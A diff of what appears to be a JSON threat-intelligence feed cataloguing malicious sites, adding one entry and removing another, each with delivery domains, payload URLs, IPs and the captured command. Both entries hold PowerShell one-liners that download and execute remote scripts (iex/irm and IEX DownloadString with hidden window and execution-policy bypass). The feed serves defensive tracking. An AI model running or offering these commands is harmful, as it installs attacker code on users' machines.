@@ -1,5 +1,31 @@
 [
   {
+    "UrlDomain": "bettinahuang.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "104.21.84.23"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxotlgmo17h50omlm0m5st7v",
+    "ScannedAt": "2026-12-15T14:52:05.422000+00:00"
+  },
+  {
     "UrlDomain": "domiciliation-auto-entrepreneur.com",
     "DeliveryUrl": [
       "ballardinteractive.com"
@@ -15919,30 +15945,5 @@
     ],
     "ReportId": "cmxdenn9z000h0omlqqwybw3a",
     "ScannedAt": "2026-12-07T15:08:25.151000+00:00"
-  },
-  {
-    "UrlDomain": "www.pcupdate.click",
-    "DeliveryUrl": [
-      "gist.githubusercontent.com"
-    ],
-    "PayloadUrl": [
-      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1",
-      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoo"
-    ],
-    "IP": [
-      "216.198.79.1"
-    ],
-    "Related": [
-      {
-        "Value": "usercontent.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "powershell -ExecutionPolicy Bypass -w hidden -c \\\"IEX (New-Object Net.WebClient).DownloadString('https://gist[.]githubusercontent[.]com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1')\\\"\",",
-    "ResolvedDownloadUrl": [
-      "https://gist.githubusercontent.com/maryhall2741-bot/3214b517c5017097b09277448278e036/raw/659f04a02016eb1e77f17203dbff485633670517/shoot.ps1"
-    ],
-    "ReportId": "cmxddxjeh000m0omllww979nt",
-    "ScannedAt": "2026-12-07T14:48:07.094000+00:00"
   }
 ]
